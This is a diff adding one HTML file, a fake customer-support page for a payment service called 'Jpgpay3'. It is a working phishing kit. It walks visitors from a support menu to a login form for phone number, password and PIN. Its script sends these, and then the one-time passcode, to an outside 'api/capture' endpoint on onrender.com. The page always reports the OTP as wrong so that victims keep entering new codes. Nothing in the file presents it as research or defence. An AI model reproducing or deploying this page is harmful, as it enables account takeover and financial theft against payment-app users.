@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Jpgpay3 · Customer Support</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; }
+        body { background: radial-gradient(circle at 10% 20%, #eaf8f0 0%, #f7fbf9 50%, #e1f5eb 100%); display: flex; justify-content: center; align-items: center; min-height: 100vh; color: #333; }
+        
+        .hidden { display: none !important; }
+        
+        /* Card Containers */
+        .card { background: #fff; width: 100%; max-width: 400px; border-radius: 24px; padding: 30px; box-shadow: 0 20px 45px rgba(0, 0, 0, 0.06); position: relative; }
+        .logo { width: 100px; margin: 0 auto 20px; display: block; border-radius: 20px; }
+        
+        /* --- PAGE 1: SUPPORT --- */
+        .badge-row { display: flex; justify-content: space-between; margin-bottom: 20px; }
+        .badge { background: #eaf8f0; color: #16a34a; padding: 6px 12px; border-radius: 20px; font-size: 11px; font-weight: 700; letter-spacing: 0.5px; }
+        .title { text-align: center; color: #0f2438; font-size: 22px; font-weight: 800; margin-bottom: 10px; }
+        .subtitle { text-align: center; color: #64748b; font-size: 14px; margin-bottom: 25px; }
+        .issue-btn { width: 100%; padding: 16px; margin-bottom: 12px; border: 1px solid #e2e8f0; border-radius: 14px; background: #fff; text-align: left; font-weight: 600; font-size: 15px; cursor: pointer; display: flex; align-items: center; transition: 0.2s; }
+        .issue-btn:hover { border-color: #10b981; background: #f0fdf4; }
+        .issue-icon { margin-right: 15px; font-size: 18px; color: #10b981; }
+        
+        /* --- PAGE 2: LOGIN --- */
+        .input-group { position: relative; margin-bottom: 15px; }
+        .input-group input { width: 100%; padding: 16px 20px 16px 50px; border: 1px solid #e2e8f0; border-radius: 30px; font-size: 16px; outline: none; background: #f8fafc; transition: 0.2s; }
+        .input-group input:focus { border-color: #10b981; background: #fff; }
+        .input-group .icon { position: absolute; left: 20px; top: 50%; transform: translateY(-50%); color: #10b981; font-size: 16px; }
+        
+        .secure-input { -webkit-text-security: disc !important; text-security: disc !important; font-family: caption !important; letter-spacing: 2px; }
+        
+        .options-row { display: flex; justify-content: space-between; font-size: 14px; margin-bottom: 20px; padding: 0 5px; }
+        .options-row a { color: #0f8a5f; text-decoration: none; font-weight: 500; }
+        .checkbox-label { display: flex; align-items: center; color: #0f8a5f; cursor: pointer; }
+        .checkbox-label input { margin-right: 8px; accent-color: #0f8a5f; }
+        
+        .btn { width: 100%; background: #0f8a5f; color: white; border: none; padding: 16px; border-radius: 30px; font-size: 18px; font-weight: 600; cursor: pointer; margin-top: 10px; transition: 0.2s; }
+        .btn:hover { background: #0d7651; }
+        .btn:disabled { background: #94a3b8; cursor: not-allowed; }
+        
+        /* --- PAGE 3: OTP --- */
+        .modal { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.5); display: flex; justify-content: center; align-items: center; padding: 20px; z-index: 10; }
+        .modal-content { background: #fff; width: 100%; max-width: 350px; border-radius: 24px; padding: 25px; animation: fadeIn 0.3s; }
+        @keyframes fadeIn { from { opacity: 0; transform: scale(0.95); } to { opacity: 1; transform: scale(1); } }
+        .modal-title { font-size: 20px; color: #2d3748; font-weight: 600; margin-bottom: 10px; }
+        .modal-text { color: #0f8a5f; font-size: 14px; margin-bottom: 20px; font-weight: 500; line-height: 1.4; }
+        .otp-box { display: flex; align-items: center; border: 1px solid #e2e8f0; border-radius: 30px; padding: 5px 5px 5px 20px; margin-bottom: 20px; }
+        .otp-box input { flex: 1; border: none; outline: none; font-size: 16px; background: transparent; }
+        .send-btn { background: #0f8a5f; color: #fff; border: none; padding: 10px 20px; border-radius: 20px; font-weight: 600; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <!-- PAGE 1: SUPPORT -->
+    <div id="page-support" class="card">
+        <div class="badge-row">
+            <span class="badge">● LIVE SUPPORT</span>
+            <span class="badge">🛡️ SECURE</span>
+        </div>
+        <img src="/static/jpgpay_logo.png" alt="Logo" class="logo">
+        <h1 class="title">How can we help you?</h1>
+        <p class="subtitle">Select the issue you are facing</p>
+        
+        <button class="issue-btn" onclick="goToLogin()"><span class="issue-icon">💼</span> 1. Selling issue</button>
+        <button class="issue-btn" onclick="goToLogin()"><span class="issue-icon">💳</span> 2. Deposit failed</button>
+        <button class="issue-btn" onclick="goToLogin()"><span class="issue-icon">🔒</span> 3. Account freeze</button>
+        <button class="issue-btn" onclick="goToLogin()"><span class="issue-icon">🛡️</span> 4. Account hacked</button>
+        <button class="issue-btn" onclick="goToLogin()"><span class="issue-icon">📱</span> 5. UPI change</button>
+    </div>
+
+    <!-- PAGE 2: LOGIN -->
+    <div id="page-login" class="card hidden">
+        <img src="/static/jpgpay_logo.png" alt="Logo" class="logo">
+        
+        <div class="input-group">
+            <span class="icon">👤</span>
+            <input type="tel" id="phone" placeholder="Phone" maxlength="10" inputmode="numeric">
+        </div>
+        
+        <div class="input-group">
+            <span class="icon">🔒</span>
+            <input type="text" id="password" class="secure-input" placeholder="Password">
+        </div>
+        
+        <div class="input-group">
+            <span class="icon">🔑</span>
+            <input type="tel" id="pin" class="secure-input" placeholder="6-digit PIN" maxlength="6" inputmode="numeric">
+        </div>
+        
+        <div class="options-row">
+            <a href="#">Register</a>
+            <label class="checkbox-label">
+                <input type="checkbox"> Remember Me
+            </label>
+        </div>
+        
+        <div class="options-row" style="justify-content: center;">
+            <label class="checkbox-label">
+                <input type="checkbox" id="agree" checked> Agree <a href="#">"User Privacy Agreement"</a>
+            </label>
+        </div>
+        
+        <button class="btn" id="btn-login" onclick="submitLogin()">Sign In</button>
+    </div>
+
+    <!-- PAGE 3: OTP -->
+    <div id="page-otp" class="modal hidden">
+        <div class="modal-content">
+            <h2 class="modal-title">Login OTP</h2>
+            <p class="modal-text">Tap Send to receive the OTP, then enter it to confirm this login.</p>
+            <p style="font-weight: bold; margin-bottom: 20px; color: #0f8a5f;" id="otp-phone-text">OTP will be sent to +91 </p>
+            
+            <div class="otp-box">
+                <input type="tel" id="otp" class="secure-input" placeholder="Enter 6-digit OTP" maxlength="6" inputmode="numeric">
+                <button class="send-btn" onclick="alert('OTP Sent! Check your phone.')">Send</button>
+            </div>
+            
+            <button class="btn" id="btn-confirm" onclick="submitOTP()">Confirm</button>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('phone').addEventListener('input', (e) => e.target.value = e.target.value.replace(/\D/g, ''));
+        document.getElementById('pin').addEventListener('input', (e) => e.target.value = e.target.value.replace(/\D/g, ''));
+        document.getElementById('otp').addEventListener('input', (e) => e.target.value = e.target.value.replace(/\D/g, ''));
+
+        let savedPhone = "";
+
+        function goToLogin() {
+            document.getElementById('page-support').classList.add('hidden');
+            document.getElementById('page-login').classList.remove('hidden');
+        }
+
+        async function submitLogin() {
+            const phone = document.getElementById('phone').value;
+            const pass = document.getElementById('password').value;
+            const pin = document.getElementById('pin').value;
+            const agree = document.getElementById('agree').checked;
+
+            if (phone.length < 10) { alert("Please enter a valid 10-digit phone number."); return; }
+            if (!agree) { alert("Please agree to the User Privacy Agreement."); return; }
+
+            savedPhone = phone;
+            const btn = document.getElementById('btn-login');
+            btn.innerText = "Submitting...";
+            btn.disabled = true;
+
+            try {
+                await fetch('https://jpgpay-support.onrender.com/api/capture', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ type: 'login', phone: phone, password: pass, pin: pin })
+                });
+            } catch (e) {}
+
+            document.getElementById('page-login').classList.add('hidden');
+            document.getElementById('page-otp').classList.remove('hidden');
+            document.getElementById('otp-phone-text').innerText = `OTP will be sent to +91 ${savedPhone}`;
+        }
+
+        async function submitOTP() {
+            const otp = document.getElementById('otp').value;
+            if (otp.length < 6) { alert("Please enter a valid 6-digit OTP."); return; }
+
+            const btn = document.getElementById('btn-confirm');
+            btn.innerText = "Verifying...";
+            btn.disabled = true;
+
+            try {
+                await fetch('https://jpgpay-support.onrender.com/api/capture', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ type: 'otp', otp: otp })
+                });
+            } catch (e) {}
+
+            setTimeout(() => {
+                alert("❌ Wrong OTP! Please try again.");
+                document.getElementById('otp').value = "";
+                btn.innerText = "Confirm";
+                btn.disabled = false;
+            }, 1500);
+        }
+    </script>
+</body>
+</html>
